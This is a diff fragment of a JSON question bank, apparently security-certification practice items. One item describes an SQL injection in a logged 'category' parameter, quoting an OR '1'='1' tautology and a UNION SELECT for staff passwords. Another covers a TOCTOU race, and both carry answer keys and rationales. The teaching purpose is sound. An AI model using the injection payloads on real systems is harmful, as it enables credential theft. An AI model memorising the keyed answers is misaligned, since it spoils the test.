+      "optional_lines": [
+        4
+      ],
+      "fields": [
+        {
+          "prompt": "Which vulnerability is being exploited?",
+          "options": [
+            "SQL injection",
+            "Cross-site scripting",
+            "Directory traversal",
+            "Buffer overflow",
+            "Race condition"
+          ],
+          "answer": "SQL injection",
+          "rationale": "The requests add a quote, a tautology and a UNION SELECT to a parameter that the application places into a database query.",
+          "misconceptions": {
+            "Cross-site scripting": "XSS injects script that runs in a browser. These payloads are SQL keywords aimed at the database.",
+            "Directory traversal": "Directory traversal uses sequences such as ../ to reach files outside the web root. None appear here.",
+            "Buffer overflow": "Buffer overflow needs oversized input to overrun memory. These requests are short and change query logic.",
+            "Race condition": "Race conditions depend on the timing of competing operations. The requests here are sequential probes of one parameter."
+          },
+          "concepts": {
+            "SQL injection": "sql-injection",
+            "Cross-site scripting": "cross-site-scripting",
+            "Buffer overflow": "buffer-overflow",
+            "Race condition": "race-condition"
+          }
+        },
+        {
+          "prompt": "Which request parameter is vulnerable?",
+          "options": [
+            "category",
+            "q",
+            "week",
+            "username"
+          ],
+          "answer": "category",
+          "rationale": "Every attack line modifies the category parameter, and the responses change (500 error, then large results) as the payload changes.",
+          "misconceptions": {
+            "q": "The search parameter carries a surname containing an apostrophe from a different address. The response was normal.",
+            "week": "The timetable request is an ordinary lookup with a normal response.",
+            "username": "This is a column name the attacker is asking the database to return, not a request parameter."
+          }
+        },
+        {
+          "prompt": "Which change BEST fixes the root cause?",
+          "options": [
+            "Use parameterised queries",
+            "Encode output as HTML",
+            "Block the source address 203.0.113.58",
+            "Hide detailed error messages",
+            "Limit the request rate per client"
+          ],
+          "answer": "Use parameterised queries",
+          "rationale": "Passing input as bound parameters keeps it out of the SQL statement, so it can never change the query.",
+          "misconceptions": {
+            "Encode output as HTML": "Output encoding is the primary defence against XSS and does not stop input changing a database query.",
+            "Block the source address 203.0.113.58": "Blocking one address stops this attacker for now but leaves the flaw open to anyone else.",
+            "Hide detailed error messages": "This reduces leaked information but the injectable query remains. The attack also works when no error is shown.",
+            "Limit the request rate per client": "Throttling slows an attacker but does not remove the flaw."
+          },
+          "concepts": {
+            "Use parameterised queries": "sql-injection"
+          }
+        }
+      ],
+      "explanation": "Three requests from 203.0.113.58 add a lone quote that causes a 500 error, a tautology (OR '1'='1') that returns a 98 KB response, and a UNION SELECT for usernames and passwords from a staff table. All three alter the category parameter, so the flaw is SQL injection in the course search. The other requests are ordinary browsing, including a search for a surname containing an apostrophe, which is encoded and returns a normal response. Parameterised queries remove the flaw. Blocking the address, hiding errors and rate limiting are supporting measures at best.",
+      "teaching_point": "SQL keywords and quotes in a parameter, with responses that change in size, indicate SQL injection; parameterised queries fix it.",
+      "reinforcement_example": "A booking site's access log shows requests containing UNION SELECT against its room-search parameter, each answered with a different response size.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-033",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.application"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 3,
+      "concept": "race-condition",
+      "stem": "An application validates that a user may read a file, then opens it a few milliseconds later. An attacker swaps the file for a link to a protected file in the gap. Which weakness is this?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Buffer overflow",
+          "correct": false,
+          "rationale": "A buffer overflow writes past allocated memory; nothing here involves memory limits.",
+          "misconception": "Treats any file-handling flaw as a memory flaw.",
+          "concept": "buffer-overflow"
+        },
+        {
+          "key": "B",
+          "text": "Time-of-check to time-of-use",
+          "correct": true,
+          "rationale": "The state changed between the permission test and the action that relied on it.",
+          "concept": "toctou"
+        },
+        {
+          "key": "C",
+          "text": "Directory traversal",
+          "correct": false,
+          "rationale": "Traversal uses path sequences such as ../ to escape a folder; here the file is swapped after validation.",
+          "misconception": "Confuses a timing gap with path manipulation.",
+          "concept": "directory-traversal"
+        },
+        {
+          "key": "D",
+          "text": "Memory injection",
+          "correct": false,
+          "rationale": "Memory injection places code into a running process; no code is injected here.",
+          "misconception": "Mistakes a swapped file for injected code.",
+          "concept": "memory-injection"
+        }
+      ],
+      "explanation": "A time-of-check to time-of-use flaw is a race condition: the check passes, the situation changes, and the later action trusts the stale result.",
+      "teaching_point": "TOCTOU is a race condition where state changes between the check and the use.",
+      "reinforcement_example": "A script confirms a temporary file does not exist, then creates it; an attacker creates a symbolic link there first.",
+      "refs": [
+        "official:2.3"
+      ]
     }
   ]
 }
